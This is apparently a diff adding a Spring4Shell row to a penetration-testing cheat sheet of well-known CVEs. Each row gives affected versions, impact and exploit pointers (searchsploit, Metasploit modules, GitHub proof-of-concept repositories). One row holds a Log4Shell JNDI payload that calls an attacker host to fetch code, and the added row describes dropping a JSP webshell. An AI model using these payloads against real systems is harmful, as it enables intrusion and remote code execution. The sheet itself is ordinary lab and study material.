@@ -1768,6 +1768,7 @@ See **classics** (EternalBlue, SambaCry, usermap, SMBGhost). Also:
 | **OpenSSL 1.0.1–1.0.1f** | CVE-2014-0160 **Heartbleed** | memory leak (creds/keys) | `nmap --script ssl-heartbleed` ; `searchsploit heartbleed` |
 | **Drupal <7.58 / <8.5.1** | CVE-2018-7600 **Drupalgeddon2** | **unauth RCE** | github **dreadlocked/Drupalgeddon2** ; `searchsploit drupal` |
 | **log4j 2.0-beta9 – 2.14.1** | CVE-2021-44228 **Log4Shell** | **unauth RCE** (JNDI) | github **kozmer/log4j-shell-poc** ; inject `${jndi:ldap://KALI/x}` into any logged field |
+| **Spring (Core) on JDK9+, Tomcat WAR** | CVE-2022-22965 **Spring4Shell** | **unauth RCE** | `searchsploit spring4shell` / github **reznok/Spring4Shell-POC** — POST crafted `class.module.classLoader...` params to drop a JSP webshell |
 | **PHP-CGI <5.3.12/<5.4.2** | CVE-2012-1823 | **RCE** (query-string arg inject) | MSF `exploit/multi/http/php_cgi_arg_injection` |
 | **phpMyAdmin 4.8.0–4.8.1** | CVE-2018-12613 | LFI → RCE | `searchsploit phpmyadmin` → EDB-**44928** |
 | **Grav CMS ≤ 1.10.7** (admin) | CVE-2021-21425 | **unauth RCE** (YAML scheduler) | EDB-**49973** (`-u http://.../grav-admin/`). Box: Astronaut |
